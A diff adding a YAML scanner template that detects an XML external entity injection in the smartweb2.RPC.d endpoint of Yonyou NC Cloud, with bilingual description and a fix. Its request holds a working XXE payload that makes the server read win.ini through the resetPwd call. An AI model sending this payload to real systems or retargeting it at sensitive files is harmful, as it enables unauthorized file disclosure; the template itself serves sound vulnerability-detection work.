@@ -1,0 +1,74 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0315
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /hrss/dorado/smartweb2.RPC.d?__rpc=true
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: __viewInstanceId=nc.bs.hrss.rm.ResetPassword~nc.bs.hrss.rm.ResetPasswordViewModel&__xml=<!DOCTYPE z [<!ENTITY Password SYSTEM "file:///C://windows//win.ini" >]><rpc transaction="10" method="resetPwd"><vps><p name="__profileKeys">%26Password;</p ></vps></rpc>
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      for 16-bit app support
+      [fonts]
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-611
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - yonyou
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 用友NC_CLOUD_smartweb2.RPC.d_XML外部实体注入
+    Description: |-
+      用友NC系统的smartweb2.RPC.d接口存在XML外部实体注入漏洞。
+      外部实体指向 `file://`，响应出现 `for 16-bit app support`、`[fonts]`（Windows win.ini 段标记）即判定（同任意文件读取）。
+      【副作用】只读取本地文件，不写文件、不外连。
+      解析器禁用外部实体时不命中。
+    Solution: '解析 XML 时禁用外部实体与 DTD（Java: `setFeature("http://apache.org/xml/features/disallow-doctype-decl", true)`；Python: 用 `defusedxml`）；升级受影响的 XML 解析库。'
+    AffectedProducts: 指纹：app="用友-UFIDA-NC"
+  en:
+    Name: Yonyou NC_CLOUD smartweb2.RPC.d XML External Entity Injection
+    Description: |-
+      XML external entity injection vulnerability exists in the smartweb2.RPC.d endpoint of the Yonyou NC system.
+      Judged when the external entity points to `file://` and the response contains `for 16-bit app support`, `[fonts]` (Windows win.ini section markers) (same as arbitrary file read).
+      [Side effects] Only reads local files; does not write files or make outbound connections.
+      No match when the parser disables external entities.
+    Solution: 'Disable external entities and DTDs when parsing XML (Java: `setFeature("http://apache.org/xml/features/disallow-doctype-decl", true)`; Python: use `defusedxml`); upgrade affected XML parsing libraries.'
+    AffectedProducts: 'Fingerprint: app="用友-UFIDA-NC"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
